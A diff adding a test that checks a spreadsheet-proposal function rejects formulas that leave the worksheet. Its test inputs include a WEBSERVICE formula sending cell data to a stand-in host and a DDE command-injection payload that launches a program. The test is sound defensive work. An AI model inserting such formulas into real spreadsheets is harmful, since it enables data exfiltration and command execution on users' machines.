@@ -117,6 +117,27 @@ describe("createExcelSpreadsheetProposal", () => {
   });
 
   it.each([
+    '=WEBSERVICE("https://example.com/?d="&A2)',
+    "=cmd|'/c calc'!A0",
+    "=SUM([Book2.xlsx]Sheet1!A1:A2)",
+    '=INDIRECT("A"&ROW())',
+  ])(
+    "refuses to propose a formula that leaves the worksheet: %s",
+    (formula) => {
+      const result = createExcelSpreadsheetProposal(
+        artifact({
+          format: "spreadsheet-v1",
+          columns: ["Value", "Total"],
+          rows: [[1, formula]],
+        }),
+        "thread-1",
+      );
+
+      expect(result).toEqual({ ok: false, reason: "unsafe_formula" });
+    },
+  );
+
+  it.each([
     ["wrong artifact type", { type: "document" }],
     ["another thread", { threadId: "thread-2" }],
     ["missing current version", { currentVersionNumber: 3 }],
